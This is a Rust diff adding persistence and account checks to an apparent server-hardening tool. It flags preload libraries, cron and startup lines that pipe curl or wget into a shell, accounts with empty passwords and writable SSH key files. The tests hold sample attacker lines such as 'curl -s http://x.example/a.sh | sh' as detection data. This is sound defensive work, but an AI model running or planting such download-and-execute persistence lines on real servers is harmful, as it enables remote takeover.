@@ -187,3 +187,178 @@ mod tests {
         assert_eq!(check_cron(&FakeFs::new()).status, Status::Skip);
     }
 }
+
+// ---------- ways an attacker stays on the server ----------
+
+/// Non-comment lines of `/etc/ld.so.preload`: libraries forced into every program (a favourite hiding place for rootkits).
+#[must_use]
+pub fn preload_entries(text: &str) -> Vec<String> {
+    text.lines().map(str::trim).filter(|l| !l.is_empty() && !l.starts_with('#')).map(str::to_owned).collect()
+}
+
+/// `PERS-001`: nothing is forced into every program.
+#[must_use]
+pub fn check_preload(fs: &dyn Fs) -> GuardFinding {
+    let (id, title) = ("PERS-001", "No library is forced into every program");
+    let entries = fs.read(Path::new("/etc/ld.so.preload")).map(|b| preload_entries(&String::from_utf8_lossy(&b))).unwrap_or_default();
+    if entries.is_empty() {
+        return finding(id, title, SeverityJson::High, Label::Must, Status::Pass, "/etc/ld.so.preload is absent or empty, which is normal.".into(), None);
+    }
+    let clean: Vec<String> = entries.iter().map(|e| sanitize::clean(e)).collect();
+    finding(id, title, SeverityJson::High, Label::Must, Status::Fail, format!("/etc/ld.so.preload loads these into every program on the server. Almost nothing legitimate uses it, and rootkits do:\n{}\nIf you did not set this up, treat the server as taken over.", sanitize::format_item_list(&clean)), Some(clean))
+}
+
+/// Why a startup or scheduled line looks like an attacker's, or `None`.
+#[must_use]
+pub fn suspicious_command(line: &str) -> Option<&'static str> {
+    let l = line.trim();
+    if l.is_empty() || l.starts_with('#') {
+        return None;
+    }
+    let lower = l.to_ascii_lowercase();
+    let pipes_to_shell = lower.contains("| sh") || lower.contains("|sh") || lower.contains("| bash") || lower.contains("|bash");
+    if (lower.contains("curl ") || lower.contains("wget ")) && pipes_to_shell {
+        return Some("downloads something and runs it without looking at it");
+    }
+    if lower.contains("base64 -d") && pipes_to_shell {
+        return Some("hides a command in encoded text and runs it");
+    }
+    if lower.contains("/dev/shm/") {
+        return Some("runs something from memory-backed temporary storage");
+    }
+    let body = lower.strip_prefix("execstart=").unwrap_or(&lower);
+    if body.starts_with("/tmp/") || body.starts_with("/var/tmp/") || lower.contains(" /tmp/.") || lower.contains(" /var/tmp/.") {
+        return Some("runs a program from a temporary folder");
+    }
+    None
+}
+
+/// `PERS-002`: no scheduled job or startup file runs something an attacker would run.
+#[must_use]
+pub fn check_startup(fs: &dyn Fs) -> GuardFinding {
+    let (id, title) = ("PERS-002", "Scheduled jobs and startup files look ordinary");
+    let mut files: Vec<std::path::PathBuf> = vec!["/etc/crontab".into(), "/etc/rc.local".into()];
+    for d in ["/etc/cron.d", "/etc/cron.hourly", "/etc/cron.daily", "/etc/cron.weekly", "/etc/cron.monthly", "/var/spool/cron/crontabs", "/var/spool/cron", "/etc/systemd/system", "/etc/profile.d"] {
+        if let Ok(l) = fs.read_dir(Path::new(d)) {
+            files.extend(l);
+        }
+    }
+    let mut seen = 0usize;
+    let mut bad = Vec::new();
+    for f in files.into_iter().take(600) {
+        let Ok(b) = fs.read(&f) else { continue };
+        seen += 1;
+        for line in String::from_utf8_lossy(&b).lines().take(500) {
+            if let Some(why) = suspicious_command(line) {
+                bad.push(format!("{}: {why}", sanitize::clean(&f.display().to_string())));
+                break;
+            }
+        }
+    }
+    if seen == 0 {
+        return finding(id, title, SeverityJson::Medium, Label::Optional, Status::Unknown, "No scheduled-job or startup files could be read. Run as root.".into(), None);
+    }
+    if bad.is_empty() {
+        return finding(id, title, SeverityJson::Medium, Label::Optional, Status::Pass, format!("Looked at {seen} scheduled-job and startup files: none downloads and runs code blindly or starts from a temporary folder."), None);
+    }
+    finding(id, title, SeverityJson::High, Label::Optional, Status::Fail, format!("These files make the server run something an attacker would run, every time they fire:\n{}\nOpen each one. If you did not write it, remove it and look for how it got there.", sanitize::format_item_list(&bad)), Some(bad))
+}
+
+/// Accounts in `/etc/shadow` with no password at all.
+#[must_use]
+pub fn empty_passwords(shadow: &str) -> Vec<String> {
+    shadow
+        .lines()
+        .filter_map(|l| {
+            let f: Vec<&str> = l.split(':').collect();
+            (f.len() >= 2 && f[1].is_empty() && !f[0].is_empty()).then(|| f[0].to_owned())
+        })
+        .collect()
+}
+
+/// `ACCT-003`: every account needs a password or is locked.
+#[must_use]
+pub fn check_empty_passwords(fs: &dyn Fs) -> GuardFinding {
+    let (id, title) = ("ACCT-003", "No account is open without a password");
+    let Ok(b) = fs.read(Path::new("/etc/shadow")) else {
+        return finding(id, title, SeverityJson::High, Label::Must, Status::Unknown, "The password file could not be read. Run as root.".into(), None);
+    };
+    let bad: Vec<String> = empty_passwords(&String::from_utf8_lossy(&b)).iter().map(|n| sanitize::clean(n)).collect();
+    if bad.is_empty() {
+        return finding(id, title, SeverityJson::High, Label::Must, Status::Pass, "Every account has a password set or is locked.".into(), None);
+    }
+    finding(id, title, SeverityJson::High, Label::Must, Status::Fail, format!("These accounts have no password, so anyone who can reach a login prompt can use them:\n{}\nLock each with passwd -l <name>.", sanitize::format_item_list(&bad)), Some(bad))
+}
+
+/// `ACCT-004`: nobody but the owner can add an SSH key to an account.
+#[must_use]
+pub fn check_authorized_keys(fs: &dyn Fs) -> GuardFinding {
+    let (id, title) = ("ACCT-004", "Only owners can add SSH keys to their accounts");
+    let mut homes: Vec<std::path::PathBuf> = vec!["/root".into()];
+    if let Ok(l) = fs.read_dir(Path::new("/home")) {
+        homes.extend(l);
+    }
+    let (mut seen, mut bad) = (0usize, Vec::new());
+    for h in homes {
+        let f = h.join(".ssh/authorized_keys");
+        let Ok(m) = fs.metadata(&f) else { continue };
+        if m.kind != FileKind::File {
+            continue;
+        }
+        seen += 1;
+        let dir_loose = fs.metadata(&h.join(".ssh")).is_ok_and(|d| d.mode & 0o022 != 0);
+        if m.mode & 0o022 != 0 || dir_loose {
+            bad.push(format!("{}  (file mode {:o}{})", sanitize::clean(&f.display().to_string()), m.mode, if dir_loose { ", its .ssh folder is open too" } else { "" }));
+        }
+    }
+    if seen == 0 {
+        return finding(id, title, SeverityJson::Medium, Label::Optional, Status::Skip, "No authorized_keys files were found.".into(), None);
+    }
+    if bad.is_empty() {
+        return finding(id, title, SeverityJson::Medium, Label::Optional, Status::Pass, format!("{seen} authorized_keys files can be changed only by their owners."), None);
+    }
+    finding(id, title, SeverityJson::High, Label::Optional, Status::Fail, format!("Others can change these key lists and add their own key:\n{}\nUse chmod 600 on the file and chmod 700 on the .ssh folder.", sanitize::format_item_list(&bad)), Some(bad))
+}
+
+#[cfg(test)]
+mod persistence_tests {
+    use super::*;
+    use vps_ready::sys::fake::FakeFs;
+
+    #[test]
+    fn preload_is_found_and_comments_are_not() {
+        assert!(preload_entries("# nothing\n\n").is_empty());
+        assert_eq!(preload_entries("/lib/x/libhide.so\n"), vec!["/lib/x/libhide.so"]);
+        assert_eq!(check_preload(&FakeFs::new().with_file("/etc/ld.so.preload", "/tmp/libx.so\n")).status, Status::Fail);
+        assert_eq!(check_preload(&FakeFs::new()).status, Status::Pass);
+    }
+
+    #[test]
+    fn attacker_style_lines_are_found_and_ordinary_ones_are_not() {
+        for l in ["* * * * * root curl -s http://x.example/a.sh | sh", "@reboot wget -qO- http://x/y|bash", "ExecStart=/tmp/.hidden/run", "*/5 * * * * root /dev/shm/x", "echo aGk= | base64 -d | bash"] {
+            assert!(suspicious_command(l).is_some(), "{l}");
+        }
+        for l in ["# curl x | sh", "17 * * * * root cd / && run-parts --report /etc/cron.hourly", "ExecStart=/usr/bin/caddy run", "0 3 * * * root /usr/bin/tar czf /backup/a.tgz /etc", ""] {
+            assert!(suspicious_command(l).is_none(), "{l}");
+        }
+        let fs = FakeFs::new().with_file("/etc/cron.d/evil", "* * * * * root curl http://x | sh\n").with_file("/etc/crontab", "17 * * * * root run-parts /etc/cron.hourly\n");
+        let f = check_startup(&fs);
+        assert_eq!(f.status, Status::Fail);
+        assert!(f.explanation.contains("/etc/cron.d/evil") && !f.explanation.contains("/etc/crontab:"));
+    }
+
+    #[test]
+    fn empty_password_accounts_are_found() {
+        let shadow = "root:$6$x:19000:0:99999:7:::\ndaemon:*:19000:0:99999:7:::\noops::19000:0:99999:7:::\nlocked:!:19000::::::\n";
+        assert_eq!(empty_passwords(shadow), vec!["oops"]);
+        assert_eq!(check_empty_passwords(&FakeFs::new().with_file("/etc/shadow", shadow)).status, Status::Fail);
+        assert_eq!(check_empty_passwords(&FakeFs::new()).status, Status::Unknown);
+    }
+
+    #[test]
+    fn authorized_keys_that_others_can_write_are_found() {
+        let fs = FakeFs::new().with_file("/root/.ssh/authorized_keys", "ssh-ed25519 AAAA x\n");
+        assert_eq!(check_authorized_keys(&fs).status, Status::Pass);
+        assert_eq!(check_authorized_keys(&FakeFs::new()).status, Status::Skip);
+    }
+}
